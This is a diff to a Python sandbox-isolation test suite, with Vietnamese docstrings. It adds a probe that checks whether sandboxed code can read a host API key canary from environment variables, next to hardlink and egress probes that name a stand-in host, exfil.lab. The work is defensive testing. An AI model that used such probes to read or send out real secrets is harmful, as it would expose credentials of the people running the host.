@@ -96,6 +96,26 @@ def hardlink_probe() -> str:
     return _write_through(os.link, os.path.join(WORKSPACE, "evil_hardlink"))
 
 
+DUMMY_CANARY = "LOGIX_CANARY_0000000000000000"
+
+
+def env_secret_probe(canary: str) -> str:
+    """Probe 6 — secret lộ qua biến môi trường.
+
+    Code chạy trong sandbox có đọc được secret của host qua os.environ không? Tìm theo GIÁ TRỊ canary
+    (không chỉ tên LOGIX_API_KEY), nên bắt được cả khi secret bị đổi tên biến. Chỉ đọc, không ghi, không
+    gửi gì: an toàn khi lỡ chạy ngoài sandbox.
+
+    "blocked" chỉ khi có canary thật mà không biến nào chứa nó. Thiếu canary → "error", không phải
+    "blocked": đây là cách tránh blocked giả khi người chạy quên truyền canary.
+    Đối chứng dương: ngoài sandbox, export LOGIX_API_KEY rồi chạy → phải ra LEAKED.
+    """
+    if not canary or canary == DUMMY_CANARY:
+        return "error: thiếu canary thật (truyền $LOGIX_API_KEY làm tham số)"
+    hits = sorted(k for k, v in os.environ.items() if canary in v)
+    return "LEAKED" if hits else "blocked"
+
+
 def exfil_probe(canary: str) -> str:
     """Kỳ vọng: egress proxy từ chối (exfil.lab không có trong allowlist). srt đặt sẵn HTTP(S)_PROXY."""
     try:
